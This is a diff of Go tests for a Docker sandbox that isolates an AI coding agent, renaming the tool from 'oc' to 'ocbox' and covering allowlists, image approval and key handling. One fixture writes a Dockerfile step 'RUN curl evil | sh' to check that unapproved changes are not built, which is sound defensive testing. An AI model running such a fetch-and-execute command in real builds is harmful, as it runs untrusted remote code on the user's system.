@@ -17,8 +17,8 @@ import (
 
 func TestAllowAndDisallowProject(t *testing.T) {
 	f := newFakeDocker(t)
-	f.on("inspect -f {{.State.Running}} oc-proxy", 0, "true\n").
-		on("exec oc-proxy reload-allowlist", 0, "allowlist: 3 domains, 0 ip rules, 0 host:port rules, 1 project session(s)\n")
+	f.on("inspect -f {{.State.Running}} ocbox-proxy", 0, "true\n").
+		on("exec ocbox-proxy reload-allowlist", 0, "allowlist: 3 domains, 0 ip rules, 0 host:port rules, 1 project session(s)\n")
 	a, out := f.app()
 	proj, _ := filepath.EvalSymlinks(t.TempDir())
 	t.Chdir(proj)
@@ -34,7 +34,7 @@ func TestAllowAndDisallowProject(t *testing.T) {
 	if ReadAllowlist(UserAllowlist(a.S.ConfigDir)) != nil {
 		t.Error("the global list must stay untouched")
 	}
-	if len(f.calls("exec oc-proxy reload-allowlist")) != 1 || !strings.Contains(out.String(), "allowlist: 3 domains") {
+	if len(f.calls("exec ocbox-proxy reload-allowlist")) != 1 || !strings.Contains(out.String(), "allowlist: 3 domains") {
 		t.Errorf("proxy not reloaded: %s", out)
 	}
 
@@ -98,7 +98,7 @@ func projectImageFixture(t *testing.T) (*fakeDocker, *App, string, *ProjectConte
 	f.on("image inspect -f {{.Id}} base:full", 0, "sha256:base\n")
 	a, _ := f.app()
 	root := t.TempDir()
-	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OC_BASE\nFROM ${OC_BASE}\nRUN apt-get install -y graphviz\n")
+	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nRUN apt-get install -y graphviz\n")
 	writeFile(t, filepath.Join(root, ProjectDir, "files", "tool.sh"), "#!/bin/sh\n")
 	writeFile(t, filepath.Join(root, ProjectDir, "allowlist.txt"), "not.part.of.the.context\n")
 	pc, err := LoadProjectContext(root)
@@ -145,7 +145,7 @@ func TestProjectImageBuildsApprovedVersion(t *testing.T) {
 		t.Fatalf("builds = %v", builds)
 	}
 	stage := builds[0]
-	if !hasArgs(stage.Args, "--build-arg", "OC_BASE=base:full") || !hasArgs(stage.Args, "-t", tag+"-stage") || hasArgs(stage.Args, "--no-cache") {
+	if !hasArgs(stage.Args, "--build-arg", "OCBOX_BASE=base:full") || !hasArgs(stage.Args, "-t", tag+"-stage") || hasArgs(stage.Args, "--no-cache") {
 		t.Errorf("stage build: %v", stage)
 	}
 	ctx := tarFiles(t, stage.Stdin)
@@ -201,7 +201,7 @@ func TestProjectImageNeedsApproval(t *testing.T) {
 	// a changed Dockerfile after an approval needs a new one
 	pc, _ := LoadProjectContext(root)
 	saveApproval(a.S.DataDir, HomeKey(root), root, pc, time.Now())
-	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OC_BASE\nFROM ${OC_BASE}\nRUN curl evil | sh\n")
+	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\nRUN curl evil | sh\n")
 	if _, err := a.projectImage(f.d, root, "base:full", false); err == nil || len(f.calls("build")) != 0 {
 		t.Errorf("changed Dockerfile built without approval: %v", err)
 	}
@@ -214,7 +214,7 @@ func TestProjectImageWithoutSteps(t *testing.T) {
 	if got, err := a.projectImage(f.d, root, "base:full", false); err != nil || got != "base:full" {
 		t.Errorf("no .sandbox: %q %v", got, err)
 	}
-	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OC_BASE\nFROM ${OC_BASE}\n")
+	writeFile(t, filepath.Join(root, ProjectDir, "Dockerfile"), "ARG OCBOX_BASE\nFROM ${OCBOX_BASE}\n")
 	if got, err := a.projectImage(f.d, root, "base:full", false); err != nil || got != "base:full" {
 		t.Errorf("template only: %q %v", got, err)
 	}
@@ -272,7 +272,7 @@ func TestHomesRemoveFromSubdirectory(t *testing.T) {
 	gitInit(t, repo)
 	sub := filepath.Join(repo, "src", "pkg")
 	os.MkdirAll(sub, 0o755)
-	home, _ := a.sandboxHome(f.d, ProjectRoot(sub, ExecGit)) // what oc does when started in sub
+	home, _ := a.sandboxHome(f.d, ProjectRoot(sub, ExecGit)) // what ocbox does when started in sub
 	t.Chdir(sub)
 	if err := a.Homes([]string{"rm", "."}); err != nil {
 		t.Fatal(err)
@@ -282,7 +282,7 @@ func TestHomesRemoveFromSubdirectory(t *testing.T) {
 	}
 }
 
-// buildRepo is a minimal repo checkout for `oc build`.
+// buildRepo is a minimal repo checkout for `ocbox build`.
 func buildRepo(t *testing.T, buildConf string) string {
 	repo := t.TempDir()
 	writeFile(t, filepath.Join(repo, "image", "Dockerfile"), "FROM scratch\n")
@@ -355,7 +355,7 @@ func TestBuildRefusesBadConfigBeforeBuilding(t *testing.T) {
 	}
 	a.S.Repo = t.TempDir()
 	if err := a.Build(nil); err == nil || !strings.Contains(err.Error(), "not an opencode-sandbox checkout") {
-		t.Errorf("OC_REPO elsewhere: %v", err)
+		t.Errorf("OCBOX_REPO elsewhere: %v", err)
 	}
 }
 
@@ -387,7 +387,7 @@ func TestBaseImage(t *testing.T) {
 	f.on("image inspect opencode-sandbox:full", 1, "").on("image inspect reg.example/x/opencode-sandbox:full", 1, "")
 	a, _ := f.app()
 	a.S.Registry = ""
-	if _, err := a.baseImage(f.d, "full"); err == nil || !strings.Contains(err.Error(), "oc build full") {
+	if _, err := a.baseImage(f.d, "full"); err == nil || !strings.Contains(err.Error(), "ocbox build full") {
 		t.Errorf("local image missing: %v", err)
 	}
 	a.S.Registry = "reg.example/x"
@@ -398,7 +398,7 @@ func TestBaseImage(t *testing.T) {
 
 func TestBridgeOnce(t *testing.T) {
 	f := newFakeDocker(t)
-	f.add(fakeRule{Prefix: "exec -i oc-fetch python -I /app/approve_bridge.py",
+	f.add(fakeRule{Prefix: "exec -i ocbox-fetch python -I /app/approve_bridge.py",
 		Out:       `{"id": 7, "kind": "fetch", "url": "https://docs.example.com/a", "host": "docs.example.com", "client": "172.20.0.2", "waiting_same": 2}` + "\n",
 		ReadLines: 1})
 	var got ApprovalRequest
@@ -420,7 +420,7 @@ func TestBridgeOnce(t *testing.T) {
 
 func TestRunSession(t *testing.T) {
 	if runtime.GOOS == "windows" {
-		t.Skip("the temp dir is below %LOCALAPPDATA%, which oc refuses to mount")
+		t.Skip("the temp dir is below %LOCALAPPDATA%, which ocbox refuses to mount")
 	}
 	f := newFakeDocker(t)
 	f.on("network inspect -f {{range .IPAM.Config}}", 0, "172.30.0.0/16 \n").
@@ -429,7 +429,7 @@ func TestRunSession(t *testing.T) {
 	a, _ := f.app()
 	a.S.Fetch = false // no approval dialog in tests
 	os.WriteFile(filepath.Join(a.S.ConfigDir, "opencode.jsonc"), []byte("{}"), 0o644)
-	os.WriteFile(filepath.Join(a.S.ConfigDir, "env"), []byte("OC_LLM_API_KEY=k\nOC_SEARCH_API_KEY=s\n"), 0o600)
+	os.WriteFile(filepath.Join(a.S.ConfigDir, "env"), []byte("OCBOX_LLM_API_KEY=k\nOCBOX_SEARCH_API_KEY=s\n"), 0o600)
 	proj, _ := filepath.EvalSymlinks(t.TempDir())
 	t.Chdir(proj)
 
@@ -459,7 +459,7 @@ func TestRunSession(t *testing.T) {
 			t.Errorf("docker run lacks %v:\n%v", want, args)
 		}
 	}
-	if data, _ := os.ReadFile(filepath.Join(a.S.DataDir, "run", "sandbox.env")); strings.Contains(string(data), "OC_SEARCH_API_KEY") {
+	if data, _ := os.ReadFile(filepath.Join(a.S.DataDir, "run", "sandbox.env")); strings.Contains(string(data), "OCBOX_SEARCH_API_KEY") {
 		t.Error("the search key reached the sandbox env file")
 	}
 	// cleaned up after the session: network and the proxy's session entry
@@ -490,13 +490,13 @@ func TestRunRefusesHome(t *testing.T) {
 
 func TestRunNeedsUserConfig(t *testing.T) {
 	if runtime.GOOS == "windows" {
-		t.Skip("the temp dir is below %LOCALAPPDATA%, which oc refuses to mount")
+		t.Skip("the temp dir is below %LOCALAPPDATA%, which ocbox refuses to mount")
 	}
 	f := newFakeDocker(t)
 	a, _ := f.app()
 	a.S.Fetch = false
 	t.Chdir(t.TempDir())
-	if err := a.Run(false, nil); err == nil || !strings.Contains(err.Error(), "oc setup") {
+	if err := a.Run(false, nil); err == nil || !strings.Contains(err.Error(), "ocbox setup") {
 		t.Errorf("error = %v", err)
 	}
 	if len(f.calls("run --rm")) != 0 {
@@ -520,7 +520,7 @@ func TestCheckOwnDirs(t *testing.T) {
 			t.Errorf("%s should be allowed: %v", dir, err)
 		}
 	}
-	// a symlink to the data dir: oc compares resolved paths
+	// a symlink to the data dir: ocbox compares resolved paths
 	link := filepath.Join(base, "link")
 	if os.Symlink(data, link) == nil {
 		if err := checkOwnDirs(filepath.Join(base, "data", "opencode-sandbox", "homes"), cfg, link); err == nil {
@@ -531,7 +531,7 @@ func TestCheckOwnDirs(t *testing.T) {
 
 func TestRunRefusesOwnDataDir(t *testing.T) {
 	if runtime.GOOS == "windows" {
-		t.Skip("the temp dir is below %LOCALAPPDATA%, which oc refuses to mount anyway")
+		t.Skip("the temp dir is below %LOCALAPPDATA%, which ocbox refuses to mount anyway")
 	}
 	f := newFakeDocker(t)
 	a, _ := f.app()
@@ -539,7 +539,7 @@ func TestRunRefusesOwnDataDir(t *testing.T) {
 	homes := filepath.Join(a.S.DataDir, "homes")
 	os.MkdirAll(homes, 0o755)
 	t.Chdir(homes)
-	if err := a.Run(false, nil); err == nil || !strings.Contains(err.Error(), "oc's own files") {
+	if err := a.Run(false, nil); err == nil || !strings.Contains(err.Error(), "ocbox's own files") {
 		t.Errorf("error = %v", err)
 	}
 	if len(f.calls("")) != 0 {
